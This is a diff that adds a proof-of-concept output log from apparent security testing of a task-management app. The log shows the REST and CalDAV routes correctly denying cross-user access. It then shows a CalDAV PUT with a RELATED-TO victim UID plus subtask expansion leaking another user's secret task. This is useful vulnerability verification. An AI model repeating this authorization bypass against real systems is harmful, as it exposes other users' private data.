@@ -1,0 +1,11 @@
+exit code 0
+[*] alice task id=1 uid=a13d4554-881c-480c-97a4-9b8b44bad76e (project 3)
+[control] REST GET alice task as bob: 403
+[control] CalDAV GET (advisory path, fixed) as bob: 404
+[control] CalDAV GET via alice project as bob: 404
+[control] REST create relation to alice task as bob: 403
+[control] bob list with expand=subtasks before attack: 200 contains secret: False
+[gap] CalDAV PUT with RELATED-TO victim uid: 201
+[gap] bob list with expand=subtasks: 200
+[gap] leaked task: {"id": 1, "title": "SECRET-df526f25f98d420983831f6ecf8419b5", "description": "salary 500k", "project_id": 3}
+PROOF: OK
